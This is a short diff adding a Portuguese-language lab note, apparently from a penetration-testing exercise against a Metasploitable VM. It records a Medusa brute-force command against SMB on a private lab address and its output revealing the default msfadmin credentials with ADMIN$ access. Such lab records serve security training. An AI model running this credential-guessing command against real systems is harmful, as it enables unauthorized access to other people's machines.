@@ -1,0 +1,8 @@
+Comando executado:
+medusa -h 192.168.56.101 -U wordlists/usuarios_smb.txt -P wordlists/senhas.txt -M smbnt -t 2 -f -v 6
+
+Resultado obtido:
+ACCOUNT FOUND: [smbnt] Host: 192.168.56.101 User: msfadmin Password: msfadmin [SUCCESS (ADMIN$ - Access Allowed)]
+
+Validação:
+Credencial confirmada com privilégio administrativo no compartilhamento ADMIN$.
